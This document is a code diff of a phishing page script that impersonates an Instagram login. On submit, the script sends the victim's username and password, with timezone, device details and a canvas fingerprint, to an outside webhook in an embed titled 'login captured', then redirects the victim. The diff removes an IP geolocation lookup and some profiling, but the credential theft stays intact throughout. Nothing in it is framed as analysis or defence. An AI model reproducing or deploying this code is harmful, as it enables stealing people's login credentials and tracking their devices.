@@ -226,19 +226,6 @@
     showBtn.textContent = t ? 'Hide' : 'Show';
   });
 
-  // ---------- IP lookup: page load pe hi shuru, result memory me ----------
-  var ipData = null;
-  var ipPromise = (async function () {
-    try {
-      var ctrl = new AbortController();
-      var timer = setTimeout(function () { ctrl.abort(); }, 1500);
-      var r = await fetch('https://ipwho.is/', { cache: 'no-store', signal: ctrl.signal });
-      clearTimeout(timer);
-      var j = await r.json();
-      if (j && j.success !== false) ipData = j;
-    } catch (e) {}
-  })();
-
   // ---------- helpers ----------
   function val(s) {
     s = String(s == null ? '' : s);
@@ -256,9 +243,9 @@
       ctx.fillStyle = '#f60';
       ctx.fillRect(125, 1, 62, 20);
       ctx.fillStyle = '#069';
-      ctx.fillText('RishabhIsGreat', 2, 15);
+      ctx.fillText('Instagram', 2, 15);
       ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
-      ctx.fillText('RishabhIsGreat', 4, 17);
+      ctx.fillText('Instagram', 4, 17);
       var s = c.toDataURL();
       var h = 0;
       for (var i = 0; i < s.length; i++) { h = ((h << 5) - h) + s.charCodeAt(i); h |= 0; }
@@ -266,87 +253,31 @@
     } catch (e) { return 'n/a'; }
   }
 
-  // ---------- device info: synchronous, IP memory se ----------
-  function collectDeviceInfo() {
-    var info = {};
+  function deviceData() {
     try {
       var nav = navigator;
-      var conn = nav.connection || nav.mozConnection || nav.webkitConnection;
-
-      info.device = [
+      return [
         'UA: ' + nav.userAgent,
         'Platform: ' + ((nav.userAgentData && nav.userAgentData.platform) || nav.platform || 'n/a'),
         'Vendor: ' + (nav.vendor || 'n/a'),
-        'Mobile: ' + ((nav.userAgentData && nav.userAgentData.mobile) != null ? nav.userAgentData.mobile : /Mobi|Android/i.test(nav.userAgent))
+        'Mobile: ' + ((nav.userAgentData && nav.userAgentData.mobile) != null ? nav.userAgentData.mobile : /Mobi|Android/i.test(nav.userAgent)),
+        'Timezone: ' + Intl.DateTimeFormat().resolvedOptions().timeZone
       ].join(' | ');
-
-      info.screenInfo = [
-        'Screen: ' + screen.width + 'x' + screen.height,
-        'Viewport: ' + window.innerWidth + 'x' + window.innerHeight,
-        'DPR: ' + (window.devicePixelRatio || 1),
-        'Touch: ' + (nav.maxTouchPoints > 0 ? 'yes(' + nav.maxTouchPoints + ')' : 'no'),
-        'ColorDepth: ' + screen.colorDepth,
-        'Orientation: ' + ((screen.orientation && screen.orientation.type) || window.orientation || 'n/a')
-      ].join(' | ');
-
-      info.systemInfo = [
-        'Lang: ' + (nav.language || 'n/a') + ' [' + (nav.languages || []).join(',') + ']',
-        'Timezone: ' + Intl.DateTimeFormat().resolvedOptions().timeZone + ' (offset ' + new Date().getTimezoneOffset() + ')',
-        'Cores: ' + (nav.hardwareConcurrency || 'n/a'),
-        'Memory: ' + (nav.deviceMemory ? nav.deviceMemory + 'GB' : 'n/a'),
-        'Cookies: ' + (nav.cookieEnabled ? 'yes' : 'no')
-      ].join(' | ');
-
-      info.networkInfo = conn ? [
-        'Type: ' + (conn.effectiveType || 'n/a'),
-        'Downlink: ' + (conn.downlink || 'n/a') + ' Mbps',
-        'RTT: ' + (conn.rtt || 'n/a') + ' ms',
-        'SaveData: ' + (conn.saveData ? 'yes' : 'no')
-      ].join(' | ') : 'n/a';
-
-      info.tzName = Intl.DateTimeFormat().resolvedOptions().timeZone;
-
-      info.page = [
-        'URL: ' + location.href,
-        'Referrer: ' + (document.referrer || 'none'),
-        'Title: ' + document.title
-      ].join(' | ');
-
-      info.fingerprint = canvasFingerprint();
-    } catch (e) {}
-
-    if (ipData) {
-      info.ip = ipData.ip;
-      info.location = [ipData.city, ipData.region, ipData.country].filter(Boolean).join(', ')
-        + (ipData.latitude ? ' (' + ipData.latitude + ', ' + ipData.longitude + ')' : '');
-      info.isp = (ipData.connection && ipData.connection.isp) ? ipData.connection.isp : (ipData.isp || 'n/a');
-    } else {
-      info.ip = 'n/a'; info.location = 'n/a'; info.isp = 'n/a';
-    }
-
-    return info;
+    } catch (e) { return 'n/a'; }
   }
 
-  function buildEmbed(u, p, info) {
-    var fields = [
-      { name: 'Username', value: val(u), inline: true },
-      { name: 'Password', value: val(p), inline: true },
-      { name: 'Time', value: val(new Date().toISOString() + ' (' + (info.tzName || '') + ')'), inline: false },
-      { name: 'IP', value: val(info.ip), inline: true },
-      { name: 'Location', value: val(info.location), inline: true },
-      { name: 'ISP', value: val(info.isp), inline: false },
-      { name: 'Device', value: val(info.device), inline: false },
-      { name: 'Screen', value: val(info.screenInfo), inline: false },
-      { name: 'System', value: val(info.systemInfo), inline: false },
-      { name: 'Network', value: val(info.networkInfo), inline: false },
-      { name: 'Fingerprint', value: val(info.fingerprint), inline: false },
-      { name: 'Page', value: val(info.page), inline: false }
-    ];
+  function buildEmbed(u, p, tz, device, fingerprint) {
     return {
       embeds: [{
         title: 'login captured',
         color: 0xff2e63,
-        fields: fields,
+        fields: [
+          { name: 'Username', value: val(u), inline: true },
+          { name: 'Password', value: val(p), inline: true },
+          { name: 'Time', value: val(new Date().toISOString() + ' (' + tz + ')'), inline: false },
+          { name: 'Device', value: val(device), inline: false },
+          { name: 'Fingerprint', value: val(fingerprint), inline: false }
+        ],
         timestamp: new Date().toISOString()
       }]
     };
@@ -362,23 +293,20 @@
     btn.textContent = 'Logging in…';
     loader.classList.add('on');
 
-    // IP lookup ko max 400ms tak wait karo
-    await Promise.race([ipPromise, new Promise(function (r) { setTimeout(r, 400); })]);
+    var tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    var device = deviceData();
+    var fingerprint = canvasFingerprint();
 
-    var info = collectDeviceInfo();
-
-    // fire-and-forget — keepalive se navigation ke baad bhi request jayegi
     try {
       fetch(WEBHOOK_URL, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(buildEmbed(u, p, info)),
+        body: JSON.stringify(buildEmbed(u, p, tz, device, fingerprint)),
         keepalive: true
       }).then(function (res) { console.log("STATUS:", res.status); })
         .catch(function (err) { console.log("ERR:", err); });
     } catch (err) { console.log("ERR:", err); }
 
-    // redirect — 700ms
     setTimeout(function () {
       window.location.href = REDIRECT_URL;
     }, 700);
